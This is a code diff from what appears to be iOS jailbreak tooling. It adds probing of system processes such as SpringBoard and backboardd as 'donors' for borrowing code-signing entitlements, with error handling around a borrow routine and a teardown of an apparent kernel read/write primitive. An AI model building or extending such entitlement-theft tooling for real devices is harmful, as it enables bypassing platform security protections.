+        NSArray<NSDictionary<NSString *, id> *> *processes =
+            KRESnapshotProcesses(&listError);
+        if (!processes) {
+            NSString *message = listError ?: @"process list failed";
+            if (error) *error = message;
+            result[@"error"] = message;
+            KREHostedEmit(log, @"donor probe: process list failed: %@",
+                          message);
+        } else {
+            KREHostedEmit(log, @"donor probe: process list ok count=%lu",
+                          (unsigned long)processes.count);
+            NSMutableDictionary<NSString *, NSNumber *> *pidByName =
+                [NSMutableDictionary dictionary];
+            for (NSDictionary *process in processes) {
+                NSString *name = process[@"name"];
+                NSNumber *pid = process[@"pid"];
+                if (name.length && pid) pidByName[name] = pid;
+            }
+            NSArray<NSString *> *names = @[
+                @"assistivetouchd", @"AccessibilityUIServer", @"axassetsd",
+                @"SpringBoard", @"backboardd", @"Preferences",
+            ];
+            for (NSString *name in names) {
+                @try {
+                    NSNumber *pidNumber = pidByName[name];
+                    if (!pidNumber) {
+                        [donorProbes addObject:@{@"name": name,
+                            @"running": @NO}];
+                        KREHostedEmit(log, @"donor probe %@: not running",
+                                      name);
+                        continue;
+                    }
+                    NSDictionary *probe = KREHOProbePID(name,
+                        pidNumber.intValue, 0, 0, log, NO, NULL, NULL);
+                    int rc = 0, err = 0;
+                    NSString *xml = KREHOCSOPSEntitlementsXML(
+                        pidNumber.intValue, &rc, &err);
+                    NSMutableDictionary *entry = [probe mutableCopy] ?:
+                        [NSMutableDictionary dictionary];
+                    entry[@"running"] = @YES;
+                    entry[@"csops_rc"] = @(rc);
+                    entry[@"csops_errno"] = @(err);
+                    entry[@"csops_has_hosting_key"] =
+                        @([xml containsString:KREHOWindowHostingEntitlement]);
+                    [donorProbes addObject:entry];
+                    KREHostedEmit(log,
+                        @"donor probe %@ pid=%d: hasH=%d hasKey=%d csopsKey=%d csops_rc=%d errno=%d H=%@ R=%@ %@",
+                        name, pidNumber.intValue,
+                        [probe[@"has_osentitlements"] boolValue],
+                        [probe[@"has_hosting_key"] boolValue],
+                        [entry[@"csops_has_hosting_key"] boolValue], rc, err,
+                        probe[@"H"] ?: @"-", probe[@"R"] ?: @"-",
+                        KREHOKeySummary(probe));
+                } @catch (NSException *exception) {
+                    NSString *message = [NSString stringWithFormat:
+                        @"donor %@ exception %@: %@", name, exception.name,
+                        exception.reason ?: @"(no reason)"];
+                    [donorProbes addObject:@{@"name": name,
+                        @"running": @YES, @"error": message}];
+                    KREHostedEmit(log, @"donor probe %@: %@", name, message);
+                }
+            }
+        }
+    } @catch (NSException *exception) {
+        NSString *message = [NSString stringWithFormat:
+            @"donor probe exception %@: %@", exception.name,
+            exception.reason ?: @"(no reason)"];
+        if (error) *error = message;
+        result[@"error"] = message;
+        KREHostedEmit(log, @"donor probe FAILED (exception caught): %@",
+                      message);
     }
     result[@"donor_probes"] = donorProbes;
-    KREHostedEmit(log, @"=== Entitlement probe end (log has every offset line) ===");
+    KREHostedEmit(log, @"=== Donor probe end ===");
     return result;
 }
 
@@ -1126,7 +1460,17 @@ NSDictionary<NSString *, id> *KREBorrowEntitlements(NSString *donorName,
             [beforeXML substringToIndex:400] : beforeXML));
 
     NSMutableArray<NSString *> *candidateNames = [NSMutableArray array];
-    NSDictionary *donorList = KREHOBuildDonorList(donorName, candidateNames);
+    NSDictionary *donorList = nil;
+    @try {
+        donorList = KREHOBuildDonorList(donorName, candidateNames);
+    } @catch (NSException *exception) {
+        NSString *message = [NSString stringWithFormat:
+            @"process snapshot exception %@: %@", exception.name,
+            exception.reason ?: @"(no reason)"];
+        if (error) *error = message;
+        KREHostedEmit(log, @"borrow failed: %@", message);
+        return @{@"success": @NO, @"error": message};
+    }
     NSDictionary *byName = donorList[@"processes"];
     if (![byName isKindOfClass:NSDictionary.class]) {
         NSString *message = donorList[@"error"] ?: @"process list failed";
@@ -1893,6 +2237,23 @@ void KREHostedOverlayShutdown(void) {
         KRERestoreEntitlements(gKREHostedLogger, NULL);
     }
     gKREHostedLogger = nil;
+}
+
+void KREHostedEmergencyTeardown(NSString *reason) {
+    NSString *text = reason.length ? reason : @"(no reason)";
+    // Use the fsync log directly so this path never takes the shared
+    // KRELogWrite lock while an exception is unwinding.
+    KREHostedAppendLogLine([NSString stringWithFormat:
+        @"[hosted] !!! emergency teardown: %@", text]);
+    if (!krw_is_ready()) {
+        KREHostedAppendLogLine(
+            @"[hosted] emergency teardown: KRW not ready; carrier socket not active");
+        return;
+    }
+    int status = krw_deinit();
+    KREHostedAppendLogLine([NSString stringWithFormat:
+        @"[hosted] emergency teardown: krw_deinit status=%d error=%@",
+        status, krw_last_error() ?: @""]);
 }
 
 // ---------------------------------------------------------------------------
